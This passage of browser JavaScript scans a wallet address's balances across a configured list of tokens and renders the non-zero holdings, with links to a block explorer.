   async function scanAllTokens(address, chainId){ var tokens=TOKENS[chainId]||[]; discoveredAssets=[]; document.getElementById('assetList').innerHTML='<span class="scan-status">Scanning '+tokens.length+' tokens...</span>'; scannerPanel.classList.add('visible'); var results=await Promise.allSettled(tokens.map(async function(t){ try{ var bal=await getTokenBalance(t.address, address); if(bal===BigInt(0)) return null; var dec=await getTokenDecimals(t.address, t.decimals); var fmt=Number(bal)/Math.pow(10,dec); return {symbol:t.symbol,address:t.address,decimals:dec,balance:fmt,rawBalance:bal.toString()}; }catch(e){ return null; } })); discoveredAssets=results.filter(function(r){ return r.status==='fulfilled'&&r.value!==null; }).map(function(r){ return r.value; }); renderAssets(); return discoveredAssets; }
   function renderAssets(){ var el=document.getElementById('assetList'); var explorer=NETWORKS[selectedNet].explorer; if(!discoveredAssets.length){ el.innerHTML='<span class="scan-status">No token balances found on this wallet/network.</span>'; return; } el.innerHTML=discoveredAssets.map(function(a){ return '<div class="asset-item"><span class="asset-symbol">'+a.symbol+'</span><span class="asset-balance">'+a.balance.toLocaleString(undefined,{maximumFractionDigits:6})+'</span><a href="'+explorer+'/token/'+a.address+'" target="_blank" style="color:#64748b;font-size:.75rem;">view</a></div>'; }).join(''); }
